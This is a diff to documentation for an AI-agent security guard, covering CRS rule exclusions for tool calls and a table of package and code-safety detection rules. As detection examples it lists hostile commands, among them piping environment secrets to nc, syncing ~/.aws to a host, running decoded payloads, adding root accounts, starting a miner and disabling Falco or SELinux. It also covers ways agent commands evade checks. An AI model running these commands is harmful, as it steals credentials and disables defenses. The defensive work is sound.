@@ -373,22 +373,46 @@ paranoia 1. A value that is itself a shell command is governed by AgentPolicy
 and the code-safety rule; flagging every backtick span would block markdown
 in message bodies.
 
-**Two CRS rules are skipped for tool calls (coraza-crs 0.5.0, B616).** CRS
-932250 and 932260 (direct Unix command execution) match a value that is itself
+**Four CRS rules are skipped for tool calls (coraza-crs 0.6.0).** CRS 932230,
+932235, 932250 and 932260 (Unix command execution) match a value that is itself
 a command, which is what the argument of a shell tool call always is, so
-`wget -qO- URL | tar xz` and `curl -s URL | jq .` were blocked on every call.
-The plugin skips those two ids for `TOOL_CALL` only (a named set in
-`plugins/coraza-detector/detector/detector.go`); in a prompt, a reply and a
-tool result they apply as before, and every other rule id applies everywhere.
-It costs the attacks that only these rules caught and `cigua-code-safety`
-does not cover: 9 of 57 hand-written attack commands (`useradd -o -u 0 -g 0`,
-`usermod -aG sudo`, `printenv [SECRET] | nc HOST PORT`, `rsync -a ~/.aws HOST:`,
-`base64 -d FILE | sh`, `nohup ./xmrig`, `pkill -9 falco`, `setenforce 0`),
-now allowed in a tool call unless an AgentPolicy stops the tool or flow
-control holds a call a tool result steered; they are residuals in the Bench
-([bench.md](bench.md#pipe-to-shell-installers-b549)). CRS 932230 and 932235
-still match other pipelines in a tool call (`curl -s URL | jq .status`,
-`ps aux | grep node`).
+`wget -qO- URL | tar xz`, `curl -s URL | jq .status` and `ps aux | grep node`
+were blocked on every call. The plugin skips those ids for `TOOL_CALL` only (a
+named set in `plugins/coraza-detector/detector/detector.go`); in a prompt, a
+reply and a tool result they apply as before, and every other rule id applies
+everywhere. Skipping 932250 and 932260 (0.5.0) cost nine of 57 hand-written
+attack commands; `cigua-code-safety` now reads a tool call for those classes and
+for what 932235 alone caught, and blocks them
+([bench.md](bench.md#tool-call-command-classes-b643)). What the skip set costs is stated where it is defined
+(`toolCallSkipped` in `detector.go`): for a tool call those four rules are
+replaced by the command rules of `cigua-code-safety`, which read less text
+than a rule that matches any pipe to a shell word, and more exactly. On the
+audits' sets, through the whole guard (2026-12-23, main as of `efb9a5f2`
+against this change): 182 of 182 attack commands of the lists blocked (main
+91), 44 of 284 ordinary commands (main 77); all 164 attack commands the third
+audit found allowed are blocked; 27 of the auditor's 338 ordinary commands
+are blocked (main 64). 29 of the 44 are other CRS rules (932160, 932370,
+932130, 932125, 934110, 942550, 942100: `cat /etc/group`, `export PATH=...`,
+`python3 -c`, `curl -s http://localhost:8080/health`), which still apply to
+tool calls (B644); 15 are the command rules, by design.
+
+The tool-call rules of `cigua-code-safety` read a command with a shell
+parser and follow what each command of the call runs, prints and writes:
+quotes and escapes, redirections, pipelines, groups, loops, functions,
+substitutions, variables with every value they may hold, the working
+directory, wrappers and runners, and the files the call wrote, downloaded,
+decoded or linked. What the reader cannot read counts against the call: a
+command the call hides, a command not read beside a sensitive name, and a
+call too long or too deep to read are findings, and every bound fails closed
+([bench.md](bench.md#tool-call-command-classes-b643) lists the classes, the
+bounds and what is still allowed). There is no exemption for the content of
+a Dockerfile any more.
+
+Static reading of a shell command cannot be complete: a command may take its
+program, its arguments or its code from state that is not in the call. The
+control that does not depend on reading the command is flow control and
+approval of the call ([agent-security.md](agent-security.md)); the command
+rules are the fallback where an agent may use a shell tool without it.
 
 ## Compressed bodies (Content-Encoding)
 
@@ -461,7 +485,7 @@ use only the standard library and never fetch anything (SEC-05, SEC-14):
 | `CG-CODE-002` | `cigua-packages` | RESPONSE, TOOL_CALL: installs of a package with an OpenSSF malicious-packages (`MAL-*`) record in the local threat-intel cache. Covers `pip`/`uv`/`poetry`/`pipx`/`conda`/`mamba`, `npm`/`yarn`/`pnpm`/`bun`, `cargo`, `go get|install`, `gem`/`bundle`, also with the manager written in any case, with a path or a Windows extension (`NPM`, `/usr/bin/npm`, `npm.cmd`), and with the manager's own flags before and between the subcommand words (`pip -q install X`, `npm --prefix /x exec X`, `uv tool -q run X`, `yarn workspace W add X`, `cargo +nightly install X`; a flag the table does not list as a value flag or a common boolean, `npm --before DATE` or `npm --regi`, is read both ways, B417); a command inside the arguments of another (`npm install a and then pip install X`) is read as its own; a quoted requirement is one word, read without its spaces or environment marker (`pip install "X >= 1"`); the text is read as written and as a JSON decoder reads it, once and twice, so an escaped separator or letter in a tool call's raw JSON (`npm install\tX`, `\u006epm i X`) hides nothing (B566), and any white space separates words (`\r`, `\v`, `\f`, a no-break space), as shlex and PowerShell split them; a third level of JSON escaping is not decoded (B566 audit); the package runners `npx`, `bunx`, `pnpx`, `uvx`, `uv tool run`, `pipx run`, `npm exec`, `pnpm dlx`, `yarn dlx` and `bun x`, and the create commands `npm init`/`npm create`, `pnpm create`, `yarn create` and `bun create`, which run the `create-` package of the name given (`npm init @s/x` runs `@s/create-x`; npm and bun add `create-` to every name, pnpm keeps one that starts with it, and `yarn create` is read both ways, as Yarn 1 and as Yarn 2, B416), read with the agent-config scanner's runner table, whose value flags are the managers' (`npx --loglevel L X`, `npx -c CMD X` and `npm init --scope @s X` run `X` and `create-X`; a runner flag the table lacks is read both ways, B419; a short flag's value in its word and a cluster of short flags as uv and pipx read them, `uvx -wX`, `uvx -qwX`, and a prefix of a pipx long flag as argparse reads it, `pipx run --spe=X`, B419 audit) (`npx --package=X bin` installs `X`; `uvx --with Y,Z X` installs `Y`, `Z` and `X`, a `--with` value read as the comma list uv reads, B414), `uv tool install` and the `--with` packages of `uv run`; and dependency lists: requirements blocks in code fences, `package.json` dependency objects, `pyproject`/`setup.py` arrays, Poetry tables | score 1.0, critical |
 | `CG-CODE-003` | `cigua-packages` | the same installs, of a name one edit away from a package on the AI watchlist (`catalog/ai-packages.yaml`; PyPI and npm only), or from an untrusted source: a plaintext or bare-public-IP index or direct URL (an index flag is read with its value, uv's `--index` also as `NAME=URL`, and pip's and pipx's `--index` as the `--index-url` it abbreviates, B418; hosts read by the guard's shared URL reader; when browsers and RFC 3986 parsers read a URL two ways, the worse host counts; an IPv4 address in shorthand, octal or hex, such as `https://3405803783/`, is a bare IP) | score 0.7; set the rule to `flag` in a profile if it is too strict. A watchlisted name from a non-default https index, a VCS URL or a direct archive scores 0.45 (reported) |
 | `CG-CODE-004` | `cigua-packages` | RESPONSE, TOOL_CALL: install of a PyPI or npm name missing from the local registry snapshot (`cigua intel sync --names all`). Skipped: direct URLs, custom indexes, conda, npm scopes, watchlisted names, ecosystems without a snapshot | score 0.45 (reported); a profile can flag or block it |
-| `CG-CODE-001` / `CG-AG-006` | `cigua-code-safety` | RESPONSE and TOOL_RESULT (`CG-CODE-001`), TOOL_CALL (`CG-AG-006`): a download piped or substituted into a shell or interpreter, PowerShell download-and-run or `-enc`, recursive `rm` of `/`, `~`, `$HOME` or a system directory, `mkfs`/`dd`/redirects to a raw disk, fork bombs, reverse shells, `chmod 777 /`, setuid shells, a credential file plus a network tool in one command. JSON tool arguments are decoded, and a string in them that is a JSON document (a tool call's `arguments` string) is decoded again; JSON escaped in other text is read as it decodes too (B566); a quote (typographic too), a clause's punctuation or a redirection against the shell word (`"... \| bash"`, `... \| sh.`, `\|sh>/dev/null`), a filter stage (`\| base64 -d \| sh`, `\| tee log \| sh`), `$SHELL` and `exec sh` do not hide the pipeline (B549). It does not run on prompts (measured in [bench.md](bench.md#pipe-to-shell-installers-b549)) | 0.9 in a reply and a tool call; in a tool result every score is capped at 0.45 (recorded, below the default threshold, so a tool result is never blocked or flagged by default; a profile that lowers the `CG-CODE-001` threshold flags it). In a reply, an https installer from a named host piped to a shell scores 0.45, and so does prose that names the pattern with no source (`curl \| sh`, `curl … \| sh`, `wget -O- URL \| bash`). The patterns match command syntax, so a tutorial quoting a working reverse shell is blocked in a reply; set `CG-CODE-001` to `flag` where that is expected |
+| `CG-CODE-001` / `CG-AG-006` | `cigua-code-safety` | RESPONSE and TOOL_RESULT (`CG-CODE-001`), TOOL_CALL (`CG-AG-006`): a download piped or substituted into a shell or interpreter, PowerShell download-and-run or `-enc`, recursive `rm` of `/`, `~`, `$HOME` or a system directory, `mkfs`/`dd`/redirects to a raw disk, fork bombs, reverse shells, `chmod 777 /`, setuid shells, a credential file plus a network tool in one command; in a tool call only, the command classes listed in [bench.md](bench.md#tool-call-command-classes-b643) (a security tool or the firewall switched off, an account or privilege change, a credential file printed, the environment, a secret or a credential directory sent, a downloaded file or a decoded payload run, a miner). JSON tool arguments are decoded, and a string in them that is a JSON document (a tool call's `arguments` string) is decoded again; JSON escaped in other text is read as it decodes too (B566); a quote (typographic too), a clause's punctuation or a redirection against the shell word (`"... \| bash"`, `... \| sh.`, `\|sh>/dev/null`), a filter stage (`\| base64 -d \| sh`, `\| tee log \| sh`), `$SHELL` and `exec sh` do not hide the pipeline (B549). It does not run on prompts (measured in [bench.md](bench.md#pipe-to-shell-installers-b549)) | 0.9 in a reply and a tool call; in a tool result every score is capped at 0.45 (recorded, below the default threshold, so a tool result is never blocked or flagged by default; a profile that lowers the `CG-CODE-001` threshold flags it). In a reply, an https installer from a named host piped to a shell scores 0.45, and so does prose that names the pattern with no source (`curl \| sh`, `curl … \| sh`, `wget -O- URL \| bash`). The patterns match command syntax, so a tutorial quoting a working reverse shell is blocked in a reply; set `CG-CODE-001` to `flag` where that is expected |
 | `CG-SPL-001` | `cigua-prompt-leak` | RESPONSE: the reply repeats the request's system prompt verbatim (case and white space ignored). The guard keeps the system text of the request for this; the Scan API takes it as `system` on `/v1/scan/message` | 200+ characters or 60% of the prompt score 0.9; 80+ characters score 0.6; shorter quotes are not reported. A paraphrased or translated leak needs a model |
 
 - The threat-intel cache is filled by `cigua intel sync`
